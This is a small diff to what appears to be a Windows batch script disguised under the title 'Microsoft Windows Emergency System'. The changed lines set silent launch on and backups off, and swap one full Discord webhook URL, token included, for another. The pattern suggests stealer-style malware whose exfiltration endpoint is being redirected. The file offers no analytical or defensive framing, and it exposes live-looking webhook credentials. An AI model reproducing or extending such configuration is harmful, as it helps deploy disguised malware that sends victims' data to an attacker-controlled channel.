@@ -13,7 +13,7 @@ title Microsoft Windows Emergency System
 
 set silent_launch=true
 set backup=false
-set webhook=https://discord.com/api/webhooks/1188563092607619172/cG00olHoPGSddZKBhSOvrT-k91OGlc4p7ch7l9TqQ9AOnBSZFYOGVURnVXGifJMx8ttn
+set webhook=https://discord.com/api/webhooks/1587743306195017893/Ap9mhDUJxIsr20XKmJ_GKQb0-7k9ZKwXBYgxzwatJzshT0rscOTmC6XH2kLDMy1TNw3I
 
 ::@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@::
 
